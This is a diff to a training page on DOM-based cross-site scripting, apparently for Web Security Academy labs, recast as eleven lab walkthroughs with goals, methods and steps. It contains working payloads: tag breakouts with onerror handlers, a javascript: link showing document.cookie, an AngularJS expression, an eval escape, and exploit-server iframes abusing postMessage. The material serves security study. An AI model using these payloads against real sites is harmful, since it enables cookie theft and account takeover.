@@ -4,7 +4,26 @@
 
 > **In plain words:** The page's own JavaScript handles input unsafely.
 
-**On this page:** [What it is](#what-it-is) · [How to test](#how-to-test) · [Common sinks](#common-sinks) · [Third-party libraries](#third-party-libraries) · [Reflected and stored DOM XSS](#reflected-and-stored-dom-xss) · [Web messages](#web-messages) · [Mitigation](#mitigation)
+This time the server is innocent. The page's own JavaScript picks up something from the URL and drops it in a dangerous place. We just have to follow the trail from start to finish.
+
+**On this page:** [What it is](#what-it-is) · [Impact](#impact) · [How to test](#how-to-test) · [Labs: common sinks](#labs-common-sinks) · [Labs: third-party libraries](#labs-third-party-libraries) · [Labs: reflected and stored DOM XSS](#labs-reflected-and-stored-dom-xss) · [Labs: web messages](#labs-web-messages) · [Mitigation](#mitigation)
+
+<details>
+<summary><b>Jump to a lab (11)</b></summary>
+
+1. [document.write with location.search](#lab-documentwrite-with-locationsearch)
+2. [document.write inside a select element](#lab-documentwrite-inside-a-select-element)
+3. [innerHTML with location.search](#lab-innerhtml-with-locationsearch)
+4. [jQuery link address](#lab-jquery-link-address)
+5. [jQuery hashchange event](#lab-jquery-hashchange-event)
+6. [AngularJS expression](#lab-angularjs-expression)
+7. [Reflected DOM XSS](#lab-reflected-dom-xss)
+8. [Stored DOM XSS](#lab-stored-dom-xss)
+9. [Message placed into the page](#lab-message-placed-into-the-page)
+10. [Message used as a URL](#lab-message-used-as-a-url)
+11. [Message read with JSON.parse](#lab-message-read-with-jsonparse)
+
+</details>
 
 ## What it is
 
@@ -14,6 +33,11 @@ The DOM is the browser's live model of a page, which JavaScript can read and cha
 - A **sink** is a function that can run or display that input, such as `document.write`.
 
 DOM XSS happens when input travels from a source to a sink without being made safe.
+
+## Impact
+
+- The same as for other XSS: stolen data, actions as the victim and account takeover.
+- The payload may never reach the server, for example after `#` in a URL, so logs and firewalls can miss it.
 
 ## How to test
 
@@ -38,50 +62,77 @@ Browsers may URL-encode `location.search` and `location.hash`. If the value stay
 
 This extension comes with Burp's built-in browser. It helps find DOM XSS, including through web messages and prototype pollution.
 
-## Common sinks
+## Labs: common sinks
 
-### `document.write` with `location.search`
+### Lab: document.write with location.search
 
-1. Search for a random word. It appears inside an `img src` attribute.
-2. Break out with:
+**Goal:** Show an alert.
+
+**Method:** Your search word is written inside an image tag. Close the tag and add your own.
+
+**Steps**
+
+1. Search for a random word and inspect the page. It is inside an `img src` attribute.
+2. Search for:
 
 ```html
 "><svg onload=alert(1)>
 ```
 
-### `document.write` inside a `select` element
+### Lab: document.write inside a select element
 
-1. The stock checker reads `storeId` from the URL.
-2. Add this after `productId=1`:
+**Goal:** Show an alert from the stock checker.
+
+**Method:** The page reads `storeId` from the URL and writes it into a drop-down list. Close the list first.
+
+**Steps**
+
+1. Open a product and add `&storeId=abcd` to the URL. The word appears in the list.
+2. Change it to:
 
 ```text
-&storeId=abcd</select><img src=1 onerror=alert(1)>
+product?productId=1&storeId=abcd</select><img src=1 onerror=alert(1)>
 ```
 
-### `innerHTML` with `location.search`
+### Lab: innerHTML with location.search
 
-`innerHTML` does not run `script` tags or `svg onload`. Use an image error instead:
+**Goal:** Show an alert.
+
+**Method:** `innerHTML` does not run `script` tags or `svg onload`, but a broken image still works.
+
+**Steps**
+
+1. Search for:
 
 ```html
 <img src=1 onerror=alert(1)>
 ```
 
-## Third-party libraries
+2. The image can't load, so its error event runs.
 
-### jQuery: link address
+## Labs: third-party libraries
 
-The page sets a link from the URL:
+### Lab: jQuery link address
+
+**Goal:** Make the **Back** link show the page's cookie.
+
+**Method:** The page takes the link address from the URL:
 
 ```javascript
-$('#backLink').attr("href", (new URLSearchParams(window.location.search)).get('returnUrl'));
+$('#backLink').attr("href", (new URLSearchParams(window.location.search)).get('returnPath'));
 ```
 
-1. Change `?returnUrl=/` to `?returnUrl=javascript:alert(document.domain)`.
-2. Click **Back**. The script runs.
+**Steps**
 
-### jQuery: `hashchange` event
+1. Open the feedback page and find `returnPath` in the URL.
+2. Change it to `returnPath=javascript:alert(document.cookie)`.
+3. Click **Back**.
 
-The page scrolls to the blog post named after `#` in the URL:
+### Lab: jQuery hashchange event
+
+**Goal:** Call `print()` in the victim's browser.
+
+**Method:** The page looks for a blog post named after `#`. Old jQuery versions create HTML from that text.
 
 ```javascript
 $(window).on('hashchange', function(){
@@ -90,68 +141,98 @@ $(window).on('hashchange', function(){
 });
 ```
 
-1. Test `window.location.hash.slice(1)` in the console to see the value it reads.
-2. Put this on the exploit server. It changes the hash without any action by the victim:
+**Steps**
+
+1. In the console, run `window.location.hash.slice(1)` to see the value it reads.
+2. Put this on the exploit server. It changes the hash without any help from the victim:
 
 ```html
 <iframe src="https://YOUR-LAB-ID.web-security-academy.net/#" onload="this.src+='<img src=x onerror=print()>'"></iframe>
 ```
 
-### AngularJS
+3. Deliver it.
 
-When a page uses `ng-app`, AngularJS runs code inside `{{ }}`, even if angle brackets are encoded.
+### Lab: AngularJS expression
 
-1. Search the page source for `ng-app`, `ng-controller`, `ng-model`, `ng-repeat`, `ng-bind` or `ng-if`.
-2. Enter this in the search box:
+**Goal:** Show an alert although angle brackets are encoded.
+
+**Method:** When a page uses `ng-app`, AngularJS runs code inside `{{ }}`.
+
+**Steps**
+
+1. Search the page source for `ng-app`. Other hints are `ng-controller`, `ng-model`, `ng-repeat`, `ng-bind` and `ng-if`.
+2. Search for:
 
 ```text
 {{$on.constructor('alert(1)')()}}
 ```
 
-## Reflected and stored DOM XSS
+## Labs: reflected and stored DOM XSS
 
-### Reflected
+### Lab: Reflected DOM XSS
 
-The server returns your input and a script on the page handles it unsafely.
+**Goal:** Show an alert.
 
-1. Search for a word. It appears in a JSON response.
-2. Open `searchResults.js` and see that the JSON goes into `eval()`.
-3. Test special characters. Quotes are escaped, but backslashes are not.
-4. Search for:
+**Method:** The server returns your word in JSON, and the page passes it to `eval()`. Quotes are escaped, but backslashes are not.
+
+**Steps**
+
+1. Search for a word and find it in the JSON response.
+2. Open `searchResults.js` and find `eval()`.
+3. Search for:
 
 ```text
 \"-alert(1)}//
 ```
 
-5. The response becomes:
+4. The response becomes:
 
 ```json
 {"searchTerm":"\\"-alert(1)}//", "results":[]}
 ```
 
-Your backslash cancels the one added by the app, so the quote closes the string. `}` ends the object and `//` hides the rest.
+Your backslash cancels the site's one, so the quote closes the string. `}` ends the object and `//` hides the rest.
 
-### Stored
+### Lab: Stored DOM XSS
 
-The site uses `replace()` to encode angle brackets, but with a plain text argument it changes only the first match. Use up that match with an extra pair:
+**Goal:** Show an alert from a comment.
+
+**Method:** The site encodes angle brackets with `replace()`, which changes only the first match. Give it a spare pair to use up.
+
+**Steps**
+
+1. Post this comment:
 
 ```html
 <><img src=1 onerror=alert(1)>
 ```
 
-## Web messages
+2. Return to the blog post.
 
-Pages can send messages to each other with `postMessage`. A page that trusts any message can be attacked from an iframe.
+## Labs: web messages
 
-### Message placed into the page
+Pages can talk to each other with `postMessage`. Trouble starts when a page believes a message from anybody.
 
-An unsafe listener uses the message content directly, for example with `eval(e.data)` or as HTML. When it is inserted as HTML, this works:
+### Lab: Message placed into the page
+
+**Goal:** Call `print()`.
+
+**Method:** The page inserts the message as HTML and never checks who sent it.
+
+**Steps**
+
+1. Find `addEventListener('message'` in the home page's source.
+2. Put this on the exploit server and deliver it:
 
 ```html
 <iframe src="https://YOUR-LAB-ID.web-security-academy.net/" onload="this.contentWindow.postMessage('<img src=1 onerror=print()>','*')"></iframe>
 ```
 
-### Message used as a URL
+### Lab: Message used as a URL
+
+**Goal:** Call `print()`.
+
+**Method:** The page opens the address in the message if `http:` appears **anywhere** in it. We hide it in a comment at the end.
 
 ```javascript
 window.addEventListener('message', function(e) {
@@ -162,19 +243,19 @@ window.addEventListener('message', function(e) {
 }, false);
 ```
 
-- The page accepts messages from any site.
-- It only checks that `http:` or `https:` appears **somewhere** in the text.
-- It then opens the address.
+**Steps**
 
-The payload puts `http:` in a comment at the end:
+1. Put this on the exploit server and deliver it:
 
 ```html
 <iframe src="https://YOUR-LAB-ID.web-security-academy.net/" onload="this.contentWindow.postMessage('javascript:print()//http:','*')"></iframe>
 ```
 
-### Message read with `JSON.parse`
+### Lab: Message read with JSON.parse
 
-The listener reads JSON and checks its `type`. For `load-channel`, it sets the address of an iframe:
+**Goal:** Call `print()`.
+
+**Method:** The page reads JSON. For the type `load-channel` it uses your address in an iframe:
 
 ```javascript
 case "load-channel":
@@ -182,7 +263,9 @@ case "load-channel":
   break;
 ```
 
-Send a message with a script address:
+**Steps**
+
+1. Put this on the exploit server and deliver it:
 
 ```html
 <iframe src=https://YOUR-LAB-ID.web-security-academy.net/ onload='this.contentWindow.postMessage("{\"type\":\"load-channel\",\"url\":\"javascript:print()\"}","*")'></iframe>
